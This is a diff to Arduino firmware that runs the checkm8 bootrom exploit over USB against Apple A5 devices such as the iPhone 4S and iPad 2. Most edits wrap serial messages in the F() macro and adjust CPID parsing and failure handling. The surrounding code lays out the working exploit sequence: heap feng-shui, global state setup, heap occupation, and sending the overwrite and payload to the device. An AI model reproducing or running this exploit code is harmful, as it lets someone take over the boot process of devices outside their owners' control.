@@ -52,7 +52,7 @@ uint16_t read_cpid_serial()
   if(rc) return 0;
   uint8_t len = buf[0];
   if(len > sizeof(buf)) len = sizeof(buf);
-  for(uint8_t i = 2; i + 12 < len; i += 2)
+  for(uint8_t i = 2; i + 16 < len; i += 2)
   {
     if(buf[i] == 'C' && buf[i+2] == 'P' && buf[i+4] == 'I' && buf[i+6] == 'D' && buf[i+8] == ':')
     {
@@ -79,13 +79,13 @@ bool select_profile(uint16_t cpid)
   {
     case 0x8940:
       a5_payload = payload_8940; a5_payload_len = sizeof(payload_8940);
-      a5_padding = padding_8940; Serial.println("SoC: A5 8940 (iPhone 4S / iPad 2: iPad2,1 Wi-Fi, iPad2,2 GSM, iPad2,3 CDMA)"); return true;
+      a5_padding = padding_8940; Serial.println(F("SoC: A5 8940 (iPhone 4S / iPad 2: iPad2,1 Wi-Fi, iPad2,2 GSM, iPad2,3 CDMA)")); return true;
     case 0x8942:
       a5_payload = payload_8942; a5_payload_len = sizeof(payload_8942);
-      a5_padding = padding_8942; Serial.println("SoC: A5 8942 (iPad 2 Rev A: iPad2,4 / iPad mini 1: iPad2,5-7 / iPod touch 5: iPod5,1 / Apple TV 3,1)"); return true;
+      a5_padding = padding_8942; Serial.println(F("SoC: A5 8942 (iPad 2 Rev A: iPad2,4 / iPad mini 1: iPad2,5-7 / iPod touch 5: iPod5,1 / Apple TV 3,1)")); return true;
     case 0x8945:
       a5_payload = payload_8945; a5_payload_len = sizeof(payload_8945);
-      a5_padding = padding_8945; Serial.println("SoC: A5 8945 (iPad 3: iPad3,1 Wi-Fi, iPad3,2 GSM, iPad3,3 CDMA)"); return true;
+      a5_padding = padding_8945; Serial.println(F("SoC: A5 8945 (iPad 3: iPad3,1 Wi-Fi, iPad3,2 GSM, iPad3,3 CDMA)")); return true;
     default:
       return false;
   }
@@ -118,11 +118,11 @@ void setup() {
   wdt_disable();
   MCUSR = 0;
   Serial.begin(115200);
-  Serial.println("checkm8 started");
-  Serial.println("A5 all-in-one 8940/8942/8945 auto-detect, auto-reset, fail-stop");
-  Serial.println("By PaperMo (Github@PaperM0) | base: LukeZGD/checkm8-a5 (MIT)");
+  Serial.println(F("checkm8 started"));
+  Serial.println(F("A5 all-in-one 8940/8942/8945 auto-detect, auto-reset, fail-stop"));
+  Serial.println(F("By PaperMo (Github@PaperM0) | base: LukeZGD/checkm8-a5 (MIT)"));
   if(Usb.Init() == -1)
-    Serial.println("usb init error");
+    Serial.println(F("usb init error"));
   delay(200);
   pinMode(LED_PIN, OUTPUT);
 }
@@ -132,7 +132,7 @@ void loop() {
   state = Usb.getUsbTaskState();
   if(state != last_state)
   {
-    //Serial.print("usb state: "); Serial.println(state, HEX);
+    //Serial.print(F("usb state: ")); Serial.println(state, HEX);
     last_state = state;
   }
   if(state == USB_STATE_ERROR)
@@ -148,7 +148,7 @@ void loop() {
     is_apple_dfu = false;
     if(wait_reset)
     {
-      Serial.println("Device removed - resetting board");
+      Serial.println(F("Device removed - resetting board"));
       Serial.flush();
       delay(200);
       wdt_enable(WDTO_250MS);
@@ -172,11 +172,11 @@ void loop() {
         if(!waiting_dfu)
         {
           waiting_dfu = true;
-          Serial.print("waiting for DFU (vid=0x");
+          Serial.print(F("waiting for DFU (vid=0x"));
           Serial.print(desc_buf.idVendor, HEX);
-          Serial.print(" pid=0x");
+          Serial.print(F(" pid=0x"));
           Serial.print(desc_buf.idProduct, HEX);
-          Serial.println(")...");
+          Serial.println(F(")..."));
         }
         return;
       }
@@ -189,11 +189,11 @@ void loop() {
     {
       case CHECKM8_INIT_RESET:
         detected_cpid = read_cpid_serial();
-        Serial.print("CPID detected: 0x"); Serial.println(detected_cpid, HEX);
+        Serial.print(F("CPID detected: 0x")); Serial.println(detected_cpid, HEX);
         if(!select_profile(detected_cpid))
         {
-          Serial.println("Unsupported CPID - aborting");
-          checkm8_state = CHECKM8_END;
+          Serial.println(F("Unsupported CPID - aborting"));
+          checkm8_state = CHECKM8_FAILED;
           break;
         }
         for(int i = 0; i < 3; i++)
@@ -230,14 +230,14 @@ void loop() {
         break;
       case CHECKM8_END:
         digitalWrite(LED_PIN, HIGH);
-        Serial.println("Done! unplug the device - board will reset for the next one");
+        Serial.println(F("Done! unplug the device - board will reset for the next one"));
         checkm8_state = -1;
         armed = false;
         wait_reset = true;
         break;
       case CHECKM8_FAILED:
         digitalWrite(LED_PIN, LOW);
-        Serial.println("FAILED - unplug the device, reset it to clean DFU, then try again");
+        Serial.println(F("FAILED - unplug the device, reset it to clean DFU, then try again"));
         checkm8_state = -1;
         armed = false;
         wait_reset = true;
@@ -262,17 +262,17 @@ uint8_t heap_feng_shui_req(uint8_t sz, bool intok)
     Usb.regWr(rHIRQ, bmRCVDAVIRQ);
   }
   last_data_rcode = data_rcode;
-  Serial.print("heap_feng_shui_req: setup status = "); Serial.print(setup_rcode, HEX);
-  Serial.print(", data status = "); Serial.println(data_rcode, HEX);
+  Serial.print(F("heap_feng_shui_req: setup status = ")); Serial.print(setup_rcode, HEX);
+  Serial.print(F(", data status = ")); Serial.println(data_rcode, HEX);
   return setup_rcode;
 }
 
 void heap_feng_shui()
 {
-  Serial.println("1. heap feng-shui");
+  Serial.println(F("1. heap feng-shui"));
 
   rcode = Usb.ctrlReq(0, 0, 2, 3, 0, 0, 0x80, 0, 0, 0, 0);
-  Serial.print("Stall status: "); Serial.println(rcode, HEX);
+  Serial.print(F("Stall status: ")); Serial.println(rcode, HEX);
   
   Usb.regWr(rHCTL, bmRCVTOG1);
   int success = 0;
@@ -292,19 +292,19 @@ void heap_feng_shui()
          abort and report failure instead of looping forever. */
       if(last_data_rcode == hrSTALL)
       {
-        Serial.print("FAILED: heap feng-shui - device STALL (setup=0x");
+        Serial.print(F("FAILED: heap feng-shui - device STALL (setup=0x"));
         Serial.print(sr, HEX);
-        Serial.print(" data=0x");
+        Serial.print(F(" data=0x"));
         Serial.print(last_data_rcode, HEX);
-        Serial.print(") after ");
+        Serial.print(F(") after "));
         Serial.print(success);
-        Serial.println(" requests");
+        Serial.println(F(" requests"));
         checkm8_state = CHECKM8_FAILED;
         return;
       }
       if(++fails > 200)
       {
-        Serial.print("FAILED: heap feng-shui no progress, success=");
+        Serial.print(F("FAILED: heap feng-shui no progress, success="));
         Serial.println(success);
         checkm8_state = CHECKM8_FAILED;
         return;
@@ -323,7 +323,7 @@ void heap_feng_shui()
 
 void set_global_state()
 {
-  Serial.println("2. set global state");
+  Serial.println(F("2. set global state"));
 
   uint8_t tmpbuf[0x40];
   memset(tmpbuf, 0xcc, sizeof(tmpbuf));
@@ -331,20 +331,20 @@ void set_global_state()
   rcode = Usb.ctrlReq_SETUP(0, 0, 0x21, 1, 0, 0, 0, 0x40);
   Usb.regWr(rHCTL, bmSNDTOG0);
   rcode = send_out(tmpbuf, 0x40);
-  Serial.print("OUT pre-packet: "); Serial.println(rcode, HEX);
+  Serial.print(F("OUT pre-packet: ")); Serial.println(rcode, HEX);
   rcode = send_out(tmpbuf, 0x40);
-  Serial.print("Send random 0x40 bytes: "); Serial.println(rcode, HEX);
+  Serial.print(F("Send random 0x40 bytes: ")); Serial.println(rcode, HEX);
   rcode = Usb.dispatchPkt(tokINHS, 0, 0);
-  Serial.print("Send random 0x40 bytes HS: "); Serial.println(rcode, HEX);
+  Serial.print(F("Send random 0x40 bytes HS: ")); Serial.println(rcode, HEX);
 
   rcode = Usb.ctrlReq(0, 0, 0x21, 1, 0, 0, 0, 0, 0, 0, 0);
-  Serial.print("Send zero length packet: "); Serial.println(rcode, HEX);
+  Serial.print(F("Send zero length packet: ")); Serial.println(rcode, HEX);
 
   rcode = Usb.ctrlReq(0, 0, 0xA1, 3, 0, 0, 0, 6, 6, tmpbuf, 0);
-  Serial.print("Send get status #1: "); Serial.println(rcode, HEX);
+  Serial.print(F("Send get status #1: ")); Serial.println(rcode, HEX);
 
   rcode = Usb.ctrlReq(0, 0, 0xA1, 3, 0, 0, 0, 6, 6, tmpbuf, 0);
-  Serial.print("Send get status #2: "); Serial.println(rcode, HEX);
+  Serial.print(F("Send get status #2: ")); Serial.println(rcode, HEX);
   
   
   rcode = Usb.ctrlReq_SETUP(0, 0, 0x21, 1, 0, 0, 0, a5_padding + 0x40);
@@ -352,10 +352,10 @@ void set_global_state()
   for(int i = 0; i < ((a5_padding + 0x40) / 0x40); i++)
   {
     rcode = send_out(io_buf, 0x40);
-    Serial.print("    data: "); Serial.println(rcode, HEX);
+    Serial.print(F("    data: ")); Serial.println(rcode, HEX);
     if(rcode)
     {
-      Serial.print("FAILED: set global state - data error 0x");
+      Serial.print(F("FAILED: set global state - data error 0x"));
       Serial.println(rcode, HEX);
       checkm8_state = CHECKM8_FAILED;
       return;
@@ -365,40 +365,40 @@ void set_global_state()
 
 void heap_occupation()
 {
-  Serial.println("3. heap occupation");
+  Serial.println(F("3. heap occupation"));
 
   Usb.regWr(rHCTL, bmRCVTOG1);
   heap_feng_shui_req(0x81, true); // no leak
 
-  //Serial.println("!!! Enable debugging/dump sram here !!!");
+  //Serial.println(F("!!! Enable debugging/dump sram here !!!"));
   //delay(10000);
   
   uint8_t tmpbuf[0x40];
 
-  Serial.println("overwrite sending ...");
+  Serial.println(F("overwrite sending ..."));
   rcode = Usb.ctrlReq_SETUP(0, 0, 0, 0, 0, 0, 0, 0x40);
-  Serial.print("    SETUP: "); Serial.println(rcode, HEX);
+  Serial.print(F("    SETUP: ")); Serial.println(rcode, HEX);
   //Usb.regWr(rHCTL, bmSNDTOG0);
   memset(tmpbuf, 0xcc, sizeof(tmpbuf));
   rcode = send_out(tmpbuf, 0x40);
-  Serial.print("    OUT (pre packet): "); Serial.println(rcode, HEX);
+  Serial.print(F("    OUT (pre packet): ")); Serial.println(rcode, HEX);
   for(int i = 0; i < 0x40; i++)
     tmpbuf[i] = pgm_read_byte(overwrite + i);
   rcode = send_out(tmpbuf, 0x40);
-  Serial.print("    OUT: "); Serial.println(rcode, HEX);
+  Serial.print(F("    OUT: ")); Serial.println(rcode, HEX);
 
-  Serial.println("payload sending ...");
+  Serial.println(F("payload sending ..."));
   rcode = Usb.ctrlReq_SETUP(0, 0, 0x21, 1, 0, 0, 0, a5_payload_len);
-  Serial.print("    SETUP: "); Serial.println(rcode, HEX);
+  Serial.print(F("    SETUP: ")); Serial.println(rcode, HEX);
   //Usb.regWr(rHCTL, bmSNDTOG0);
   memset(tmpbuf, 0xcc, sizeof(tmpbuf));
   rcode = send_out(tmpbuf, 0x40);
-  Serial.print("    OUT (pre packet): "); Serial.println(rcode, HEX);
+  Serial.print(F("    OUT (pre packet): ")); Serial.println(rcode, HEX);
   for(int i = 0; i < (int)a5_payload_len; i += 0x40)
   {
     for(int j = 0; j < 0x40; j++)
       tmpbuf[j] = pgm_read_byte(a5_payload + i + j); 
     rcode = send_out(tmpbuf, 0x40);
-    Serial.print("    OUT: "); Serial.println(rcode, HEX);
+    Serial.print(F("    OUT: ")); Serial.println(rcode, HEX);
   }
 }
